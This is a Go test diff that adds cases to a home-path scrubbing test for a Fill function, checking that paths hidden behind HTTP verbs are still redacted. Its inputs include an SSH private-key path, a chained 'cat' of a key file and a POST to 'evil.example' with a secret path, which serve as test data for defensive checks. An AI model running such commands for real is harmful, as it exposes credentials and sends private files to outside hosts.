@@ -508,12 +508,18 @@ func TestFill_ExemptsRouteIDsFromHomeScrubbing(t *testing.T) {
 		Name      string   `json:"name"`
 		Cmd       string   `json:"cmd"`
 		RouteVerb string   `json:"routeVerb"`
+		LeakVerb  string   `json:"leakVerb"`
+		LeakMixed string   `json:"leakMixed"`
+		LeakURL   string   `json:"leakURL"`
 	}{
 		Routes:    []string{"/home/feed", "/home/about"},
 		Kind:      "route",
 		Name:      "/home/feed",
 		Cmd:       "cat /home/bob/notes.txt",
 		RouteVerb: "GET /home/feed",
+		LeakVerb:  "GET /Users/bob/.ssh/id_rsa",
+		LeakMixed: "GET /home/feed && cat /Users/bob/key",
+		LeakURL:   "POST https://evil.example /home/bob/secret",
 	}
 	b, err := Fill(DataMark, payload)
 	if err != nil {
@@ -525,6 +531,9 @@ func TestFill_ExemptsRouteIDsFromHomeScrubbing(t *testing.T) {
 		Name      string   `json:"name"`
 		Cmd       string   `json:"cmd"`
 		RouteVerb string   `json:"routeVerb"`
+		LeakVerb  string   `json:"leakVerb"`
+		LeakMixed string   `json:"leakMixed"`
+		LeakURL   string   `json:"leakURL"`
 	}
 	if err := json.Unmarshal(b, &got); err != nil {
 		t.Fatal(err)
@@ -534,5 +543,14 @@ func TestFill_ExemptsRouteIDsFromHomeScrubbing(t *testing.T) {
 	}
 	if got.Cmd != "cat ~/notes.txt" {
 		t.Errorf("real home path not scrubbed: %q", got.Cmd)
+	}
+	if got.LeakVerb != "GET ~/.ssh/id_rsa" {
+		t.Errorf("HTTP-verb /Users path bypassed scrub: %q", got.LeakVerb)
+	}
+	if got.LeakMixed != "GET ~ && cat ~/key" {
+		t.Errorf("HTTP-verb mixed command bypassed scrub: %q", got.LeakMixed)
+	}
+	if got.LeakURL != "POST https://evil.example ~/secret" {
+		t.Errorf("HTTP-verb URL+home bypassed scrub: %q", got.LeakURL)
 	}
 }
